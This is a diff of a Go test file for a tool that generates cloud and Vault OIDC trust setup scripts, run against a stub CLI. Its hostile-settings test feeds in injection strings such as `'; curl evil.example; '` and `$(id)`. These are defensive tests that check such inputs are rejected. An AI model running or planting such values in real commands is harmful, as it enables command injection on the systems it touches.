@@ -80,6 +80,11 @@ func azure(target setup.AzureTarget) generator {
 	}
 }
 
+func managedIdentity(group, name string) setup.AzureTarget {
+	identity := &setup.AzureManagedIdentity{ResourceGroup: group, Name: name}
+	return setup.AzureTarget{TenantID: tenantID, ClientID: clientID, ManagedIdentity: identity}
+}
+
 func vault(target setup.VaultTarget) generator {
 	return func(t *testing.T, trust setup.Trust) (*setup.Setup, error) {
 		return setup.Vault(trust, target, fixture(t, "jwks.json"))
@@ -106,9 +111,7 @@ var documentCases = []documentCase{
 		name:  "gcp-service-account",
 		trust: setup.Trust{Issuer: ownIssuer, Subject: namespaceSubject, Audience: gcpAudience},
 		generate: gcp(setup.GCPTarget{
-			PoolProvider:   poolProvider,
-			ServiceAccount: "loader@example-plant.iam.gserviceaccount.com",
-			PoolExists:     true,
+			PoolProvider: poolProvider, ServiceAccount: "loader@example-plant.iam.gserviceaccount.com", PoolExists: true,
 		}),
 	},
 	{
@@ -122,23 +125,14 @@ var documentCases = []documentCase{
 		generate: azure(setup.AzureTarget{TenantID: tenantID, ClientID: clientID}),
 	},
 	{
-		name:  "azure-managed-identity",
-		trust: setup.Trust{Issuer: cloudIssuer, Subject: dagSubject, Audience: azureAudience},
-		generate: azure(setup.AzureTarget{
-			TenantID:        tenantID,
-			ClientID:        clientID,
-			ManagedIdentity: &setup.AzureManagedIdentity{ResourceGroup: "rg_(plant)", Name: "dagu-loader"},
-		}),
+		name:     "azure-managed-identity",
+		trust:    setup.Trust{Issuer: cloudIssuer, Subject: dagSubject, Audience: azureAudience},
+		generate: azure(managedIdentity("rg_(plant)", "dagu-loader")),
 	},
 	{
-		name:  "vault",
-		trust: setup.Trust{Issuer: ownIssuer, Subject: dagSubject, Audience: vaultAudience, LocalSteps: true},
-		generate: vault(setup.VaultTarget{
-			Address:   vaultAddress + "/",
-			Mount:     "dagu/osaka/",
-			Role:      "nightly-backup",
-			Namespace: "admin/plant/",
-		}),
+		name:     "vault",
+		trust:    setup.Trust{Issuer: ownIssuer, Subject: dagSubject, Audience: vaultAudience, LocalSteps: true},
+		generate: vault(setup.VaultTarget{Address: vaultAddress + "/", Mount: "dagu/osaka/", Role: "nightly-backup", Namespace: "admin/plant/"}),
 	},
 	{
 		name:     "vault-existing-mount",
@@ -188,9 +182,10 @@ func TestCLICalls(t *testing.T) {
 		t.Parallel()
 		calls := runScript(t, caseNamed(t, "aws").CLI)
 		require.Len(t, calls, 2)
-		assert.Equal(t, []string{
-			"aws", "iam", "create-open-id-connect-provider", "--url=" + cloudIssuer, "--client-id-list=" + awsAudience,
-		}, calls[0].args)
+		// The AWS CLI fetches the value of a flag that is a URL, which an
+		// audience can be. It takes the JSON as it is.
+		require.Equal(t, []string{"aws", "iam", "create-open-id-connect-provider", "--cli-input-json"}, calls[0].args[:4])
+		assert.JSONEq(t, `{"Url": "`+cloudIssuer+`", "ClientIDList": ["`+awsAudience+`"]}`, calls[0].args[4])
 		assert.JSONEq(t, `{
 			"Version": "2012-10-17",
 			"Statement": [{
@@ -219,10 +214,22 @@ func TestCLICalls(t *testing.T) {
 		assert.Equal(t, "principal://iam.googleapis.com/"+pool+"/subject/"+namespaceSubject, calls[2].flag(t, "--member"))
 	})
 
+	t.Run("Azure", func(t *testing.T) {
+		t.Parallel()
+		calls := append(runScript(t, caseNamed(t, "azure").CLI), runScript(t, caseNamed(t, "azure-managed-identity").CLI)...)
+		require.Len(t, calls, 2)
+		assert.Equal(t, clientID, calls[0].flag(t, "--id"))
+		assert.JSONEq(t, `{"name": "dagu-namespace-plant-334a2ecd", "issuer": "`+cloudIssuer+`", "subject": "`+namespaceSubject+`",
+			"audiences": ["`+azureAudience+`"]}`, calls[0].flag(t, "--parameters"))
+		assert.Subset(t, calls[1].args, []string{"--identity-name=dagu-loader", "--resource-group=rg_(plant)",
+			"--issuer=" + cloudIssuer, "--subject=" + dagSubject, "--audiences=" + azureAudience})
+	})
+
 	t.Run("Vault", func(t *testing.T) {
 		t.Parallel()
-		calls := runScript(t, caseNamed(t, "vault").CLI)
+		calls := runScript(t, caseNamed(t, "vault").CLI, "VAULT_ADDR="+vaultAddress+"/")
 		require.Len(t, calls, 3)
+		assert.Equal(t, vaultAddress+"/ admin/plant ", calls[0].vaultEnv)
 		var config struct {
 			BoundIssuer string   `json:"bound_issuer"`
 			PublicKeys  []string `json:"jwt_validation_pubkeys"`
@@ -245,6 +252,8 @@ func TestCLICalls(t *testing.T) {
 		// A trust in the wrong account or subscription is a hole.
 		assert.Empty(t, failingScript(t, caseNamed(t, "aws").CLI, "STUB_ACCOUNT=444455556666"))
 		assert.Empty(t, failingScript(t, caseNamed(t, "azure-managed-identity").CLI, "STUB_CLIENT_ID="+tenantID))
+		// The CLI would send the admin's token to a Vault that the DAG names.
+		assert.Empty(t, failingScript(t, caseNamed(t, "vault").CLI, "VAULT_ADDR=https://vault.example.org"))
 		// A mount that cannot be enabled may already serve other logins.
 		assert.Len(t, failingScript(t, caseNamed(t, "vault").CLI, "STUB_FAILS=1"), 1)
 	})
@@ -273,8 +282,15 @@ func TestCLICalls(t *testing.T) {
 	t.Run("VaultExistingMount", func(t *testing.T) {
 		t.Parallel()
 		script := caseNamed(t, "vault-existing-mount").CLI
-		assert.Len(t, runScript(t, script), 2, "new role")
-		assert.Len(t, runScript(t, script, "STUB_READ_ERROR=", "STUB_SUBJECT="+serverSubject), 2, "role of this sub")
+		calls := runScript(t, script)
+		require.Len(t, calls, 2, "new role")
+		assert.Equal(t, vaultAddress+"  ", calls[0].vaultEnv, "the DAG logs in without a namespace")
+		// The admin may have narrowed the role with claims of their own.
+		sameSubject := []string{"STUB_READ_ERROR=", "STUB_SUBJECT=" + serverSubject}
+		calls = runScript(t, script, append(sameSubject, "STUB_AUDIENCES=["+vaultAudience+"]")...)
+		require.Len(t, calls, 1, "role of this trust")
+		assert.Contains(t, calls[0].args, "auth/jwt/config")
+		assert.Empty(t, failingScript(t, script, append(sameSubject, "STUB_AUDIENCES=[other]")...), "role of another audience")
 		assert.Empty(t, failingScript(t, script, "STUB_READ_ERROR=", "STUB_SUBJECT="+dagSubject), "role of another sub")
 		assert.Empty(t, failingScript(t, script, "STUB_READ_ERROR=", "STUB_SUBJECT="), "role of any sub")
 		assert.Empty(t, failingScript(t, script, "STUB_READ_ERROR=permission denied"), "role that cannot be read")
@@ -310,10 +326,6 @@ func TestHostileSettings(t *testing.T) {
 	withSubject := func(subject string) setup.Trust {
 		return setup.Trust{Issuer: cloudIssuer, Subject: subject, Audience: awsAudience}
 	}
-	managed := func(group, name string) setup.AzureTarget {
-		identity := &setup.AzureManagedIdentity{ResourceGroup: group, Name: name}
-		return setup.AzureTarget{TenantID: tenantID, ClientID: clientID, ManagedIdentity: identity}
-	}
 	awsRole := aws(setup.AWSTarget{RoleARN: roleARN})
 	for _, v := range []string{
 		`'; curl evil.example; '`, "$(id)", "`id`", `"`, `\`, `${file("x")}`, "%{if true}", "a\nb", "\n", " ", "*", "?a=b", "#", "é",
@@ -334,8 +346,8 @@ func TestHostileSettings(t *testing.T) {
 			{"project", valid, gcp(setup.GCPTarget{PoolProvider: poolProvider, Project: "plant" + v})},
 			{"tenant_id", valid, azure(setup.AzureTarget{TenantID: tenantID + v, ClientID: clientID})},
 			{"client_id", valid, azure(setup.AzureTarget{TenantID: tenantID, ClientID: clientID + v})},
-			{"resource group", valid, azure(managed("rg"+v, "dagu"))},
-			{"managed identity", valid, azure(managed("rg", "dagu"+v))},
+			{"resource group", valid, azure(managedIdentity("rg"+v, "dagu"))},
+			{"managed identity", valid, azure(managedIdentity("rg", "dagu"+v))},
 			{"address", valid, vault(setup.VaultTarget{Address: vaultAddress + v, Mount: "jwt", Role: "dagu"})},
 			{"mount", valid, vault(setup.VaultTarget{Address: vaultAddress, Mount: "jwt" + v, Role: "dagu"})},
 			{"role", valid, vault(setup.VaultTarget{Address: vaultAddress, Mount: "jwt", Role: "dagu" + v})},
@@ -452,13 +464,9 @@ func TestUnusableTrust(t *testing.T) {
 		{"NoAudience", cloudIssuer, dagSubject, "", awsRole, "audience"},
 		{"AWSIssuerPort", ownIssuer, dagSubject, awsAudience, awsRole, "port"},
 		{"AWSIssuerWildcard", cloudIssuer + "/*", dagSubject, awsAudience, awsRole, "wildcard"},
-		{"AWSFileAudience", cloudIssuer, dagSubject, "file:///etc/hosts", awsRole, "file"},
 		{"GCPLongSubject", ownIssuer, dagSubject + long, gcpAudience, gcpProvider, "at most 127"},
 		{"GCPReservedID", ownIssuer, dagSubject, gcpAudience, gcp(setup.GCPTarget{PoolProvider: pool + "/providers/gcp-x"}), "gcp-"},
-		{
-			"VaultHTTPAddress", ownIssuer, dagSubject, vaultAudience,
-			vault(setup.VaultTarget{Address: "http://127.0.0.1:8200", Mount: "jwt", Role: "dagu"}), "address",
-		},
+		{"VaultHTTPAddress", ownIssuer, dagSubject, vaultAudience, vault(setup.VaultTarget{Address: "http://127.0.0.1:8200"}), "address"},
 		{"AzureLongIssuer", cloudIssuer + long, dagSubject, azureAudience, azureApplication, "issuer has"},
 		{"AzureLongSubject", cloudIssuer, dagSubject + long, azureAudience, azureApplication, "sub has"},
 		{"AzureLongAudience", cloudIssuer, dagSubject, azureAudience + long, azureApplication, "audience has"},
@@ -548,6 +556,8 @@ type cliCall struct {
 	stdin string
 	// keyFile is the content of the file that --jwk-json-path names.
 	keyFile string
+	// vaultEnv is the Vault CLI's address, namespace, and agent address.
+	vaultEnv string
 }
 
 func (c cliCall) flag(t *testing.T, name string) string {
@@ -568,6 +578,7 @@ case "$*" in
 *" describe "*oidc.issuerUri*) echo "$STUB_ISSUER"; exit ;;
 *" describe "*oidc.allowedAudiences*) echo "$STUB_AUDIENCES"; exit ;;
 "read -field=bound_issuer "*) printf %s "$STUB_ISSUER"; exit ;;
+"read -field=bound_audiences "*) printf %s "$STUB_AUDIENCES"; exit ;;
 "read -field=bound_subject "*)
   [ -z "$STUB_READ_ERROR" ] || { echo "$STUB_READ_ERROR" >&2; exit 2; }
   printf %s "$STUB_SUBJECT"
@@ -577,6 +588,7 @@ esac
 call="$STUB_CALLS/$(($(ls "$STUB_CALLS" | wc -l) + 100))"
 mkdir "$call"
 printf '%s\0' "${0##*/}" "$@" >"$call/args"
+printf %s "$VAULT_ADDR $VAULT_NAMESPACE $VAULT_AGENT_ADDR" >"$call/vault-env"
 for arg in "$@"; do
   case $arg in
   -) cat >"$call/stdin" ;;
@@ -618,7 +630,8 @@ func execScript(t *testing.T, script string, env ...string) ([]cliCall, error) {
 	cmd.Dir = workDir
 	cmd.Env = append(os.Environ(), "PATH="+bin+string(os.PathListSeparator)+os.Getenv("PATH"), "STUB_CALLS="+callsDir,
 		"STUB_ACCOUNT=111122223333", "STUB_CLIENT_ID="+clientID, "STUB_ISSUER="+ownIssuer,
-		"STUB_AUDIENCES="+gcpAudience, "STUB_READ_ERROR=No value found at auth/jwt/role/dagu")
+		"STUB_AUDIENCES="+gcpAudience, "STUB_READ_ERROR=No value found at auth/jwt/role/dagu",
+		"VAULT_ADDR="+vaultAddress, "VAULT_NAMESPACE=of-the-admin", "VAULT_AGENT_ADDR=http://127.0.0.1:8100")
 	cmd.Env = append(cmd.Env, env...)
 	output, runErr := cmd.CombinedOutput()
 	t.Logf("exit: %v, output: %s", runErr, output)
@@ -639,9 +652,10 @@ func execScript(t *testing.T, script string, env ...string) ([]cliCall, error) {
 			return string(data)
 		}
 		calls = append(calls, cliCall{
-			args:    strings.Split(strings.TrimSuffix(read("args"), "\x00"), "\x00"),
-			stdin:   read("stdin"),
-			keyFile: read("key-file"),
+			args:     strings.Split(strings.TrimSuffix(read("args"), "\x00"), "\x00"),
+			stdin:    read("stdin"),
+			keyFile:  read("key-file"),
+			vaultEnv: read("vault-env"),
 		})
 	}
 	return calls, runErr
